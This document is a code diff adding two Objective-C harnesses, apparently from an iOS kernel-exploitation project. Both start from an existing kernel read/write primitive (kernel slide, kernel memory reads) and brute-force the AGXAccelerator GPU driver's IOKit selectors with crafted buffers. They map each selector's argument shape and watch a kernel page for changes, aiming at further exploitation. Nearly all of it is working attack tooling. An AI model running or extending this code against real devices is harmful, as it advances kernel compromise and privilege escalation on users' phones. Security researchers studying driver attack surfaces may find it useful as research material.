@@ -2551,3 +2551,247 @@ static void CtxRace4Entry(void)
 
 __attribute__((constructor(106)))
 static void CtxRace4Ctor(void){ CtxRace4Entry(); }
+
+
+// ============================================================================
+// CTX-RACE5: ABI discovery for the 56 live AGX selectors (race4 census)
+//   race4 proved sel 0..55 EXIST (badArgument = size check, not unsupported).
+//   Here we find each selector's accepted argument shape with ZEROED buffers
+//   (safest: zeroed args mostly fail closed), then watch the H page for any
+//   selector that actually executes. Known anchors: sel6 struct=0x410, sel7
+//   scalar=1 (from v1). Output = ABI table for targeted remove/set hunting.
+//   Launch with env CTX_RACE5=1.
+// ============================================================================
+static void CtxRace5Entry(void)
+{
+    int argc = *_NSGetArgc(); char **argv = *_NSGetArgv();
+    BOOL hit = NO;
+    for (int i = 1; i < argc; ++i) if (strcmp(argv[i], "--ctx-race5") == 0) hit = YES;
+    if (!hit && getenv("CTX_RACE5") != NULL) hit = YES;
+    if (!hit) return;
+
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        @autoreleasepool {
+            PLog(@"CTX_RACE5 begin pid=%d", getpid());
+            UATWriteReport(@"ctx_race5.log");
+            EnsureKernelcache();
+            int st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st == KRWStatusSlideStaged)
+                st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st != KRWStatusOK) { PLog(@"krw_init FAIL (%d)", st); exit(1); }
+            uint64_t slide = krw_info().kernelSlide;
+            BOOL sess = (krw_kread_bulk_session_begin() == 0);
+            uint64_t H = 0;
+            krw_kreadbuf(kUAT_HGlobStatic + slide, &H, 8);
+            PLog(@"KRW ready slide=%#llx H=%#llx sess=%d", slide, H, sess);
+
+            io_service_t svc = IOServiceGetMatchingService(kIOMainPortDefault,
+                IOServiceMatching("AGXAccelerator"));
+            io_connect_t conn = 0;
+            kern_return_t kr0 = IOServiceOpen(svc, mach_task_self(), 1, &conn);
+            if (kr0 != 0 || !conn) { PLog(@"open fail 0x%x", kr0); exit(2); }
+            PLog(@"conn=%u", conn);
+
+            uint64_t hBase[8] = {0};
+            if (H) for (int s = 0; s < 8; ++s) krw_kreadbuf(H + (uint64_t)s*8, &hBase[s], 8);
+
+            uint8_t inBuf[0x800]; memset(inBuf, 0, sizeof(inBuf));
+            uint8_t outBuf[0x800];
+            uint64_t inS[8]; uint64_t outS[8];
+
+            // ---- Phase A: scalar-count scan (struct=0) ----
+            PLog(@"--- phase A: scalar counts 0..8, struct=0 ---");
+            int shapeFound[56]; for (int i=0;i<56;++i) shapeFound[i]=-1;
+            for (uint32_t sel = 0; sel < 56; ++sel) {
+                for (uint32_t nc = 0; nc <= 8; ++nc) {
+                    memset(inS, 0, sizeof(inS));
+                    uint32_t outSz = 0;
+                    kern_return_t kr = IOConnectCallMethod(conn, sel,
+                        inS, nc, NULL, 0, NULL, NULL, NULL, &outSz);
+                    // 0x2c2=badArgument AND 0x2bf=IPCError are BOTH size rejections.
+                    // Only kr==0 (or a driver-side error) means the method executed.
+                    if (kr != 0xe00002c2 && kr != 0xe00002bf) {
+                        PLog(@"sel %2u scalars=%u -> kr=0x%x", sel, nc, kr);
+                        shapeFound[sel] = (int)nc;
+                        break;
+                    }
+                }
+            }
+
+            // ---- Phase B: struct-size scan for those still badArg at all scalar counts ----
+            PLog(@"--- phase B: struct sizes, scalars=0 ---");
+            const uint32_t sizes[] = {8,0x10,0x18,0x20,0x28,0x30,0x38,0x40,0x48,0x60,0x80,0x100,0x180,0x200,0x300,0x410,0x600};
+            for (uint32_t sel = 0; sel < 56; ++sel) {
+                if (shapeFound[sel] >= 0) continue;
+                for (int si = 0; si < 17; ++si) {
+                    uint32_t sz = sizes[si];
+                    memset(inBuf, 0, sz); memset(outBuf, 0, sizeof(outBuf));
+                    // v1-proven shape: NO scalar output (NULL,NULL), struct out = 16B.
+                    // Passing outCnt=8 caused IPCError on every selector.
+                    uint32_t outSz = 16;
+                    kern_return_t kr = IOConnectCallMethod(conn, sel,
+                        NULL, 0, inBuf, sz, NULL, NULL, outBuf, &outSz);
+                    if (kr != 0xe00002c2 && kr != 0xe00002bf) {
+                        PLog(@"sel %2u struct=%#x -> kr=0x%x outSz=%#x out0=%#llx", sel, sz, kr, outSz, *(uint64_t*)outBuf);
+                        shapeFound[sel] = 1000 + (int)sz;
+                        break;
+                    }
+                }
+            }
+
+            // ---- summary + H watch ----
+            int nShape = 0;
+            NSMutableString *tbl = [NSMutableString string];
+            for (uint32_t sel = 0; sel < 56; ++sel) {
+                if (shapeFound[sel] >= 0) {
+                    nShape++;
+                    if (shapeFound[sel] >= 1000)
+                        [tbl appendFormat:@"%u:struct%#x ", sel, shapeFound[sel]-1000];
+                    else
+                        [tbl appendFormat:@"%u:scalar%d ", sel, shapeFound[sel]];
+                }
+            }
+            PLog(@"ABI shapes found: %d/56", nShape);
+            PLog(@"ABI table: %@", tbl);
+
+            if (H) {
+                uint64_t now[8] = {0};
+                for (int s = 0; s < 8; ++s) krw_kreadbuf(H + (uint64_t)s*8, &now[s], 8);
+                int ch = 0; for (int s = 0; s < 8; ++s) if (now[s]!=hBase[s]) ch++;
+                PLog(@"H delta after full ABI scan: %d/8 words", ch);
+                PLog(@"H now: %016llx %016llx %016llx %016llx", now[0],now[1],now[2],now[3]);
+                PLog(@"H now2: %016llx %016llx %016llx %016llx", now[4],now[5],now[6],now[7]);
+            }
+            PLog(@"CTX_RACE5 done");
+            UATWriteReport(@"ctx_race5.log");
+            exit(0);
+        }
+    });
+}
+
+__attribute__((constructor(107)))
+static void CtxRace5Ctor(void){ CtxRace5Entry(); }
+
+
+// ============================================================================
+// CTX-RACE6: checkpointed ABI scan (race5 died mid-scan after sel41 kr=0)
+//   Adds: (1) positive control sel6/struct0x410 must return 0 before scanning,
+//   (2) per-call checkpoint flushed to disk so a crash pinpoints the selector,
+//   (3) CTX_RACE6_SKIP="n,n" to skip known-killer selectors,
+//   (4) H-page sample after every selector that actually executes.
+//   Launch with env CTX_RACE6=1.
+// ============================================================================
+static void CR6Checkpoint(NSString *s){
+    NSString *p = [NSString stringWithFormat:@"%@/Documents/cr6_checkpoint.txt",
+                   NSHomeDirectory()];
+    [s writeToFile:p atomically:YES encoding:NSUTF8StringEncoding error:nil];
+}
+static void CtxRace6Entry(void)
+{
+    int argc = *_NSGetArgc(); char **argv = *_NSGetArgv();
+    BOOL hit = NO;
+    for (int i = 1; i < argc; ++i) if (strcmp(argv[i], "--ctx-race6") == 0) hit = YES;
+    if (!hit && getenv("CTX_RACE6") != NULL) hit = YES;
+    if (!hit) return;
+
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        @autoreleasepool {
+            PLog(@"CTX_RACE6 begin pid=%d", getpid());
+            UATWriteReport(@"ctx_race6.log");
+            EnsureKernelcache();
+            int st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st == KRWStatusSlideStaged)
+                st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st != KRWStatusOK) { PLog(@"krw_init FAIL (%d)", st); exit(1); }
+            uint64_t slide = krw_info().kernelSlide;
+            BOOL sess = (krw_kread_bulk_session_begin() == 0);
+            uint64_t H = 0;
+            krw_kreadbuf(kUAT_HGlobStatic + slide, &H, 8);
+            PLog(@"KRW ready slide=%#llx H=%#llx sess=%d", slide, H, sess);
+
+            io_service_t svc = IOServiceGetMatchingService(kIOMainPortDefault,
+                IOServiceMatching("AGXAccelerator"));
+            io_connect_t conn = 0;
+            if (IOServiceOpen(svc, mach_task_self(), 1, &conn) != 0 || !conn) {
+                PLog(@"open fail"); exit(2);
+            }
+
+            // ---- positive control: v1-proven sel6 must succeed ----
+            { uint8_t qIn[0x410]; uint8_t qOut[16];
+              memset(qIn,0,sizeof qIn); memset(qOut,0,sizeof qOut);
+              uint32_t osz = 16;
+              kern_return_t kc = IOConnectCallMethod(conn,6,NULL,0,qIn,0x410,NULL,NULL,qOut,&osz);
+              PLog(@"POSITIVE CONTROL sel6 struct0x410 kr=0x%x qid=%#llx", kc, *(uint64_t*)qOut);
+              UATWriteReport(@"ctx_race6.log");
+              if (kc != 0) { PLog(@"control FAILED - aborting, call shape wrong"); exit(3); }
+              uint64_t qid = *(uint64_t*)qOut;
+              IOConnectCallMethod(conn,7,&qid,1,NULL,0,NULL,NULL,NULL,NULL);
+            }
+
+            // skip list
+            int skip[56]; for (int i=0;i<56;++i) skip[i]=0;
+            const char *sk = getenv("CTX_RACE6_SKIP");
+            if (sk) { NSString *s=[NSString stringWithUTF8String:sk];
+                for (NSString *t in [s componentsSeparatedByString:@","]) {
+                    int v=[t intValue]; if (v>=0&&v<56) { skip[v]=1; PLog(@"skip sel %d", v); } } }
+
+            uint64_t hBase[8]={0};
+            if (H) for (int s=0;s<8;++s) krw_kreadbuf(H+(uint64_t)s*8,&hBase[s],8);
+
+            uint8_t inBuf[0x800]; uint8_t outBuf[16]; uint64_t inS[8];
+            const uint32_t sizes[]={8,0x10,0x18,0x20,0x28,0x30,0x38,0x40,0x48,0x60,0x80,0x100,0x180,0x200,0x300,0x410,0x600};
+            int nExec=0;
+            NSMutableString *exec=[NSMutableString string];
+
+            for (uint32_t sel=0; sel<56; ++sel) {
+                if (skip[sel]) continue;
+                BOOL done=NO;
+                // scalar shapes first
+                for (uint32_t nc=0; nc<=4 && !done; ++nc) {
+                    CR6Checkpoint([NSString stringWithFormat:@"sel %u scalars %u", sel, nc]);
+                    memset(inS,0,sizeof inS);
+                    uint32_t osz=0;
+                    kern_return_t kr=IOConnectCallMethod(conn,sel,inS,nc,NULL,0,NULL,NULL,NULL,&osz);
+                    if (kr!=0xe00002c2 && kr!=0xe00002bf && kr!=0xe00002c7) {
+                        PLog(@"EXEC sel %2u scalars=%u kr=0x%x", sel, nc, kr);
+                        [exec appendFormat:@"%u:s%u(0x%x) ",sel,nc,kr];
+                        nExec++; done=YES;
+                    }
+                }
+                // struct shapes
+                for (int si=0; si<17 && !done; ++si) {
+                    uint32_t sz=sizes[si];
+                    CR6Checkpoint([NSString stringWithFormat:@"sel %u struct %#x", sel, sz]);
+                    memset(inBuf,0,sz); memset(outBuf,0,sizeof outBuf);
+                    uint32_t osz=16;
+                    kern_return_t kr=IOConnectCallMethod(conn,sel,NULL,0,inBuf,sz,NULL,NULL,outBuf,&osz);
+                    if (kr!=0xe00002c2 && kr!=0xe00002bf && kr!=0xe00002c7) {
+                        PLog(@"EXEC sel %2u struct=%#x kr=0x%x out0=%#llx", sel, sz, kr, *(uint64_t*)outBuf);
+                        [exec appendFormat:@"%u:st%#x(0x%x) ",sel,sz,kr];
+                        nExec++; done=YES;
+                    }
+                }
+                if (done && H) {
+                    uint64_t now[8]={0};
+                    for (int s=0;s<8;++s) krw_kreadbuf(H+(uint64_t)s*8,&now[s],8);
+                    int ch=0; for (int s=0;s<8;++s) if (now[s]!=hBase[s]) ch++;
+                    if (ch) {
+                        PLog(@"  ** H CHANGED after sel %u: %d/8", sel, ch);
+                        PLog(@"     %016llx %016llx %016llx %016llx", now[0],now[1],now[2],now[3]);
+                        for (int s=0;s<8;++s) hBase[s]=now[s];
+                    }
+                    UATWriteReport(@"ctx_race6.log");
+                }
+            }
+            CR6Checkpoint(@"completed");
+            PLog(@"executed selectors: %d", nExec);
+            PLog(@"exec table: %@", exec);
+            PLog(@"CTX_RACE6 done");
+            UATWriteReport(@"ctx_race6.log");
+            exit(0);
+        }
+    });
+}
+
+__attribute__((constructor(108)))
+static void CtxRace6Ctor(void){ CtxRace6Entry(); }
